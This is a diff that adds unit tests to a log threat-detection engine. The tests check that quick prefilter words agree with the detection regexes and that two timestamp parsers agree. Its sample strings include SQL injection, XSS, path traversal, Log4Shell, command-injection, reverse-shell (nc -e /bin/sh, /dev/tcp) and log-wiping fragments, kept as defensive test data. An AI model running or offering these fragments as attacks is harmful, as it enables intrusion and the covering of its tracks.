@@ -4,6 +4,7 @@ import unittest
 from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).parent.parent / "src" / "engines"))
+import detection  # noqa: E402
 from detection import LogParser, ThreatAnalyzer  # noqa: E402
 
 NORMAL = [
@@ -105,6 +106,42 @@ class DetectionTest(unittest.TestCase):
             a.process(LogParser.parse(failures(1, ip=f"9.9.{i // 250}.{i % 250}")[0]))
         self.assertLessEqual(len(a._seen["fail"]), 50)
         self.assertEqual(a.threats, [])
+
+
+class SpeedTest(unittest.TestCase):
+    """The quick checks that skip slow patterns must never hide an attack."""
+
+    def test_every_way_to_match_a_pattern_passes_the_quick_check(self):
+        samples = {
+            "SSH_FAILED": ["Failed password for root from 1.2.3.4"],
+            "SQL_INJECTION": ["UNION ALL SELECT", "' or '1'='1", "or 5 = 5", "; drop  table x", "xp_cmdshell", "SLEEP(5", "Benchmark(9", "UNION \u017fELECT"],
+            "XSS": ["<SCRIPT>", "JavaScript:", "<img src=x onerror="],
+            "PATH_TRAVERSAL": ["../../", "..\\..\\", "../etc/", "..\\windows\\"],
+            "LOG4SHELL": ["${JNDI:"],
+            "COMMAND_INJECTION": ["; cat /etc/x", "|whoami", "&& ID;", "$(wget http", "`curl http"],
+            "REVERSE_SHELL": ["nc 1.2.3.4 -e /bin/sh", "bash -i", "/dev/tcp/1", "reverse_shell"],
+            "C2_TRAFFIC": ["C2 beacon", "Cobalt Strike"],
+            "DATA_EXFILTRATION": ["Exfil"],
+            "LOG_TAMPERING": ["rm -rf /var/log", "history -c"],
+            "SETUID_CHANGE": ["chmod u+s", "chmod 4755"],
+            "SCANNER_TOOL": ["sqlmap", "nikto", "masscan", "nmap", "gobuster", "dirbuster", "port scan"],
+            "KERNEL_PANIC": ["kernel panic", "\u212aernel panic"],
+        }
+        self.assertEqual(samples.keys(), detection.PATTERNS.keys())
+        self.assertEqual(detection.WORDS.keys(), detection.PATTERNS.keys())
+        for name, texts in samples.items():
+            for text in texts:
+                for form in (text, text.upper(), text.lower()):
+                    if detection.PATTERNS[name][0].search(form):
+                        self.assertTrue(detection._may_match(detection.WORDS[name], form), (name, form))
+                self.assertTrue(detection.PATTERNS[name][0].search(text), (name, text))
+
+    def test_times_are_read_the_same_with_and_without_the_shortcut(self):
+        for text in ("Apr  6 10:00:05", "06/Apr/2026:10:00:05 +0530", "2026-04-06T10:00:05Z", "2026-04-06 10:00:05,1234567+02:00",
+                     "2026-04-06T10:00:05.5", "2026-04-06T24:00:05Z", "2026-04-06T10:00:60Z", "Apr 31 10:00:05", "-", "10:00:05"):
+            slow, quick = detection._read_time(text), detection._epoch(text)
+            self.assertEqual(slow is None, quick is None, text)
+            self.assertAlmostEqual(slow or 0, quick or 0, 5, text)
 
 
 if __name__ == "__main__":
